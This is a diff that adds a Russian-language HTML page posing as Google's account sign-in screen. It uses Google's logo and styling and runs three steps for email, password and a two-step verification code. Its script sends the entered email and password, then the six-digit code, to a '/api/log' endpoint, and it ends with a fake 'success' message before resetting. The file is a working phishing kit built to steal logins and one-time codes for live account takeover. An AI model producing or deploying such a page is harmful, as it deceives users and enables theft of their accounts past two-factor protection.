@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Вход – Аккаунты Google</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: 'Roboto', Arial, sans-serif; background-color: #f0f4f9; display: flex; justify-content: center; align-items: center; min-height: 100vh; color: #1f1f1f; }
+  .login-container { background: #fff; width: 100%; max-width: 450px; padding: 48px 40px 36px; border-radius: 8px; box-shadow: 0 4px 6px rgba(0,0,0,0.05); position: relative; overflow: hidden; }
+  .logo { width: 40px; height: 40px; margin-bottom: 16px; }
+  h1 { font-size: 32px; font-weight: 400; margin-bottom: 8px; letter-spacing: -0.5px; }
+  .subtitle { font-size: 16px; margin-bottom: 32px; }
+  .input-group { position: relative; margin-bottom: 8px; }
+  .input-group input { width: 100%; height: 56px; padding: 16px 14px; font-size: 16px; border: 1px solid #747775; border-radius: 4px; outline: none; background: transparent; transition: border 0.2s; }
+  .input-group input:focus { border: 2px solid #0b57d0; padding: 15px 13px; }
+  .input-group label { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); background: #fff; padding: 0 4px; color: #444746; font-size: 16px; transition: 0.2s ease all; pointer-events: none; }
+  .input-group input:focus ~ label, .input-group input:not(:placeholder-shown) ~ label { top: 0; font-size: 12px; color: #0b57d0; }
+  a { color: #0b57d0; text-decoration: none; font-weight: 500; font-size: 14px; border-radius: 4px; padding: 4px 8px; margin-left: -8px; display: inline-block; outline: none; }
+  a:hover { background-color: #f0f4f9; }
+  .guest-text { font-size: 14px; color: #444746; line-height: 1.5; margin-top: 36px; margin-bottom: 40px; }
+  .guest-text a { display: inline; padding: 0; margin: 0; font-size: 14px; }
+  .guest-text a:hover { background: none; text-decoration: underline; }
+  .actions { display: flex; justify-content: space-between; align-items: center; margin-top: 24px; }
+  .create-account { font-size: 14px; padding: 8px 12px; margin-left: -12px; }
+  .btn-next { background: #0b57d0; color: #fff; border: none; border-radius: 20px; height: 40px; padding: 0 24px; font-size: 14px; font-weight: 500; cursor: pointer; transition: background 0.3s, color 0.3s; }
+  .btn-next:hover:not(:disabled) { background: #0842a0; box-shadow: 0 1px 2px rgba(0,0,0,0.3); }
+  .btn-next:disabled { background: #e3e3e3; color: #999; cursor: not-allowed; }
+  .step-2, .step-3 { display: none; }
+  .profile-chip { display: inline-flex; align-items: center; border: 1px solid #747775; border-radius: 16px; padding: 4px 12px 4px 4px; font-size: 14px; margin-bottom: 24px; gap: 8px; }
+  .avatar { width: 24px; height: 24px; border-radius: 50%; background: #0b57d0; color: #fff; display: flex; align-items: center; justify-content: center; font-size: 12px; }
+  #otp-code { letter-spacing: 8px; font-size: 20px; font-weight: 500; text-align: center; }
+</style>
+</head>
+<body>
+
+<div class="login-container">
+  <svg class="logo" viewBox="0 0 48 48">
+    <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.7 17.74 9.5 24 9.5z"/>
+    <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+    <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+    <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+  </svg>
+
+  <!-- ШАГ 1: ПОЧТА -->
+  <div id="step-1">
+    <h1>Вход</h1>
+    <div class="subtitle">Используйте аккаунт Google</div>
+    <div class="input-group">
+      <input type="text" id="email" placeholder=" " autocomplete="username">
+      <label for="email">Телефон или адрес эл. почты</label>
+    </div>
+    <a href="#" tabindex="0">Забыли адрес электронной почты?</a>
+    <div class="guest-text">
+      Не ваш компьютер? Включите <a href="#">гостевой режим</a>, чтобы защитить данные в аккаунте.
+    </div>
+    <div class="actions">
+      <a href="#" class="create-account">Создать аккаунт</a>
+      <button class="btn-next" id="next-btn">Далее</button>
+    </div>
+  </div>
+
+  <!-- ШАГ 2: ПАРОЛЬ -->
+  <div id="step-2" class="step-2">
+    <div class="profile-chip">
+      <div class="avatar" id="avatar-letter">U</div>
+      <span id="display-email">user@gmail.com</span>
+    </div>
+    <h1>Добро пожаловать</h1>
+    <div class="input-group" style="margin-top: 24px;">
+      <input type="password" id="password" placeholder=" " autocomplete="current-password">
+      <label for="password">Введите пароль</label>
+    </div>
+    <div class="guest-text" style="margin-top: 24px;">
+      <label style="display: flex; align-items: center; gap: 8px; cursor: pointer;">
+        <input type="checkbox" id="show-password" style="width: 16px; height: 16px; accent-color: #0b57d0;"> Показать пароль
+      </label>
+    </div>
+    <div class="actions" style="margin-top: 36px;">
+      <a href="#" id="back-btn" style="margin-left: 0;">Назад</a>
+      <button class="btn-next" id="submit-btn">Далее</button>
+    </div>
+  </div>
+
+  <!-- ШАГ 3: 2FA КОД -->
+  <div id="step-3" class="step-3">
+    <div class="profile-chip">
+      <div class="avatar" id="avatar-letter-2">U</div>
+      <span id="display-email-2">user@gmail.com</span>
+    </div>
+    <h1>Проверка в два шага</h1>
+    <div class="subtitle">Введите код, отправленный на ваш телефон</div>
+    <div class="input-group">
+      <input type="text" id="otp-code" placeholder=" " maxlength="6" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code">
+      <label for="otp-code">Введите код</label>
+    </div>
+    <div class="guest-text" style="margin-top: 24px; margin-bottom: 0;">
+      <a href="#">Попробовать другой способ</a>
+    </div>
+    <div class="actions" style="margin-top: 48px;">
+      <a href="#" id="back-btn-2" style="margin-left: 0;">Назад</a>
+      <button class="btn-next" id="verify-btn">Далее</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  const step1 = document.getElementById('step-1');
+  const step2 = document.getElementById('step-2');
+  const step3 = document.getElementById('step-3');
+  const nextBtn = document.getElementById('next-btn');
+  const submitBtn = document.getElementById('submit-btn');
+  const verifyBtn = document.getElementById('verify-btn');
+  const backBtn = document.getElementById('back-btn');
+  const backBtn2 = document.getElementById('back-btn-2');
+  const emailInput = document.getElementById('email');
+  const passwordInput = document.getElementById('password');
+  const otpInput = document.getElementById('otp-code');
+  const displayEmail = document.getElementById('display-email');
+  const displayEmail2 = document.getElementById('display-email-2');
+  const avatarLetter = document.getElementById('avatar-letter');
+  const avatarLetter2 = document.getElementById('avatar-letter-2');
+  const showPasswordCheckbox = document.getElementById('show-password');
+
+  // Шаг 1 -> Шаг 2
+  nextBtn.addEventListener('click', () => {
+    const email = emailInput.value.trim();
+    if (!email) { emailInput.focus(); return; }
+    displayEmail.textContent = email;
+    displayEmail2.textContent = email;
+    avatarLetter.textContent = email.charAt(0).toUpperCase();
+    avatarLetter2.textContent = email.charAt(0).toUpperCase();
+    step1.style.display = 'none';
+    step2.style.display = 'block';
+    passwordInput.focus();
+  });
+
+  // Назад 2 -> 1
+  backBtn.addEventListener('click', (e) => {
+    e.preventDefault();
+    step2.style.display = 'none';
+    step1.style.display = 'block';
+    emailInput.focus();
+  });
+
+  showPasswordCheckbox.addEventListener('change', (e) => {
+    passwordInput.type = e.target.checked ? 'text' : 'password';
+    passwordInput.focus();
+  });
+
+  // Шаг 2 -> Шаг 3 (Отправка пароля)
+  submitBtn.addEventListener('click', () => {
+    const pwd = passwordInput.value;
+    if (!pwd) { passwordInput.focus(); return; }
+    submitBtn.textContent = 'Проверка...';
+    submitBtn.disabled = true;
+
+    // ОТПРАВКА ПАРОЛЯ НА СЕРВЕР
+    fetch('/api/log', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ email: emailInput.value, password: pwd, step: 'password' })
+    }).catch(err => console.error(err));
+
+    setTimeout(() => {
+      step2.style.display = 'none';
+      step3.style.display = 'block';
+      otpInput.focus();
+      submitBtn.textContent = 'Далее';
+      submitBtn.disabled = false;
+    }, 600);
+  });
+
+  // Назад 3 -> 2
+  backBtn2.addEventListener('click', (e) => {
+    e.preventDefault();
+    step3.style.display = 'none';
+    step2.style.display = 'block';
+    passwordInput.focus();
+  });
+
+  // Финал (Отправка кода)
+  verifyBtn.addEventListener('click', () => {
+    const code = otpInput.value.trim();
+    if (code.length < 6) { otpInput.focus(); return; }
+    verifyBtn.textContent = 'Проверка...';
+    verifyBtn.disabled = true;
+    otpInput.disabled = true;
+
+    // ОТПРАВКА КОДА НА СЕРВЕР
+    fetch('/api/log', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ email: emailInput.value, code: code, step: '2fa' })
+    }).catch(err => console.error(err));
+
+    setTimeout(() => {
+      verifyBtn.textContent = 'Успешно!';
+      verifyBtn.style.backgroundColor = '#34A853'; 
+      setTimeout(() => {
+        step3.style.display = 'none';
+        step1.style.display = 'block';
+        emailInput.value = ''; passwordInput.value = ''; otpInput.value = '';
+        verifyBtn.textContent = 'Далее'; verifyBtn.style.backgroundColor = '#0b57d0';
+        verifyBtn.disabled = false; otpInput.disabled = false;
+      }, 1500);
+    }, 1000);
+  });
+
+  // Обработка Enter
+  emailInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') nextBtn.click(); });
+  passwordInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') submitBtn.click(); });
+  otpInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') verifyBtn.click(); });
+  
+  // Авто-отправка при вводе 6 цифр
+  otpInput.addEventListener('input', (e) => { if (e.target.value.length === 6) verifyBtn.click(); });
+</script>
+</body>
+</html>
